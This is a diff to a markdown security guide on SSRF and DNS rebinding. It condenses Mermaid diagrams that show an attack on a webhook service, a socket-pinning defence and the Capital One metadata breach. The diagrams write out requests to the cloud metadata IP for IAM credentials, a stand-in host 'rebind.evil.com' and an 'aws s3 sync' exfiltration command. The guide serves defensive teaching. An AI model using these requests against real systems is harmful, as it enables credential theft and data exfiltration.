@@ -16,36 +16,22 @@
 
 Server-Side Request Forgery (SSRF) and Insecure Deserialization exploit the server's elevated trust position within the network topology and the runtime execution process.
 
+#### Vulnerable Outbound Fetch (SSRF Blast Radius)
+
 ```mermaid
 flowchart TD
-    subgraph ExternalZone ["Untrusted Internet (Zero Trust)"]
-        Attacker["Hostile Caller<br/>(URL: http://169.254.169.254/latest/meta-data/)"]
-    end
+    Attacker["Hostile Caller (url=169.254.169.254)"] -->|"POST /webhook/test"| App["Webhook Service (With IAM Role)"]
+    App -.->|"Blind Fetch"| IMDS["IMDS 169.254.169.254 (IAM STS Keys)"]
+    App -.->|"Port 6379 / 9090"| Internal["Internal Redis & Admin RPC"]
+```
 
-    subgraph CloudVPC ["Corporate Cloud VPC & Private Subnet"]
-        AppServer["Application Gateway & Webhook Service<br/>(Has IAM Role Attached)"]
-        
-        subgraph InternalNetwork ["Protected Internal Network (No External Ingress)"]
-            Metadata["Cloud Instance Metadata Service<br/>(169.254.169.254: Temporary IAM STS Keys)"]
-            RedisCluster["Internal Cache / Redis<br/>(Port 6379: Unauthenticated)"]
-            AdminService["Internal Admin RPC / Metrics<br/>(Port 9090 / Kubernetes API)"]
-        end
-    end
+#### Hardened Outbound Gateway Guard
 
-    Attacker -->|"1. POST /webhook/test?url=..."| AppServer
-    AppServer -.->|"Vulnerable: Blind Outbound Fetch"| Metadata
-    Metadata -.->|"Exfiltrates AWS/GCP IAM Keys"| AppServer
-    AppServer -.->|"Attacks Unauthenticated Internal Port"| RedisCluster
-    AppServer -.->|"Accesses Cluster Secrets"| AdminService
-
-    subgraph HardenedClient ["Hardened Outbound Gateway Guard"]
-        DNSCheck["Custom DNS Resolver & Filter<br/>(Rejects 10.0.0.0/8, 127.0.0.0/8, 169.254.0.0/16)"]
-        SocketPin["TCP Socket Pinning to Validated Public IP"]
-        NoRedirects["Redirect Engine: Disabled (302 Not Followed)"]
-    end
-
-    AppServer --> HardenedClient
-    HardenedClient -->|"Public Egress Only"| ExternalInternet["Public Verified Webhook Target"]
+```mermaid
+flowchart TD
+    App["Webhook Service"] --> DNS["Pre-Dial DNS Filter (Block RFC 1918 / Link-Local)"]
+    DNS --> Pin["TCP Socket Pinning (No Redirects)"]
+    Pin -->|"Public Egress Only"| Ext["Verified Public Target"]
 ```
 
 ### The DNS Rebinding Attack & Socket Pinning Defense
@@ -54,26 +40,17 @@ A naive defense resolves the hostname to check if it points to `127.0.0.1`, and 
 
 ```mermaid
 sequenceDiagram
-    autonumber
-    actor Attacker as Hostile Actor
-    participant App as Backend Webhook Service
-    participant AttackerDNS as Attacker Authoritative Nameserver
-    participant InternalTarget as AWS Metadata (169.254.169.254)
+    actor Attacker as Attacker & Evil DNS
+    participant App as Webhook Service
+    participant IMDS as IMDS (169.254.169.254)
 
-    Attacker->>App: POST /preview?url=http://rebind.evil.com/secret
-    Note over App: Step 1: Validation Phase (Time of Check)
-    App->>AttackerDNS: Resolve IP for rebind.evil.com
-    AttackerDNS-->>App: A Record: 93.184.216.34 (TTL = 1s, Public IP)
-    Note over App: Validation Passes! 93.184.216.34 is a public IP.
-    
-    Note over App: Step 2: Connection Phase (Time of Use)
-    App->>App: Invokes standard http.Get("http://rebind.evil.com/secret")
-    Note over App: TTL expired! HTTP client resolves DNS a second time!
-    App->>AttackerDNS: Re-resolve IP for rebind.evil.com
-    AttackerDNS-->>App: A Record: 169.254.169.254 (Cloud Metadata IP)
-    App->>InternalTarget: GET /secret (TCP Connection to 169.254.169.254)
-    InternalTarget-->>App: AWS IAM Role Credentials returned
-    App-->>Attacker: Leaks AWS STS Temporary Security Token
+    Attacker->>App: POST /preview?url=http://rebind.evil.com
+    App->>Attacker: Check: Resolve rebind.evil.com
+    Attacker-->>App: 93.184.216.34 (TTL=1s, Public IP OK)
+    App->>Attacker: Use: http.Get() re-resolves after TTL
+    Attacker-->>App: 169.254.169.254 (Metadata IP)
+    App->>IMDS: GET /secret -> Returns IAM Credentials
+    App-->>Attacker: Leaks AWS STS Token
 ```
 
 ---
@@ -113,20 +90,17 @@ sequenceDiagram
 
 ```mermaid
 sequenceDiagram
-    autonumber
     actor Attacker as Hostile Actor
-    participant WAF as Misconfigured ModSecurity WAF EC2
-    participant IMDS as AWS EC2 Metadata Service (IMDSv1)
-    participant S3 as Production Customer S3 Buckets
+    participant WAF as ModSecurity WAF EC2
+    participant AWS as AWS IMDSv1 & S3
 
-    Attacker->>WAF: GET /?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/WAF-Role
-    Note over WAF: ModSecurity proxy trusted input and fetched URL blindly
-    WAF->>IMDS: GET /latest/meta-data/iam/security-credentials/WAF-Role
-    IMDS-->>WAF: AWS AccessKeyId, SecretAccessKey, and Token
-    WAF-->>Attacker: 200 OK (Full AWS IAM Temporary Security Token)
-    Note over Attacker: Attacker configures AWS CLI with stolen STS credentials
-    Attacker->>S3: aws s3 sync s3://capitalone-credit-applications/ ./dump
-    S3-->>Attacker: Exfiltrates 106M records (SSNs, balances, credit scores)
+    Attacker->>WAF: GET /?url=http://169.254.169.254/.../WAF-Role
+    Note over WAF: Proxy fetches URL blindly
+    WAF->>AWS: GET /latest/meta-data/iam/.../WAF-Role
+    AWS-->>WAF: AccessKeyId, SecretAccessKey, Token
+    WAF-->>Attacker: 200 OK (AWS IAM STS Token)
+    Attacker->>AWS: aws s3 sync s3://credit-apps/ ./dump
+    AWS-->>Attacker: Exfiltrates 106M records
 ```
 
 #### What Happened & Root Cause
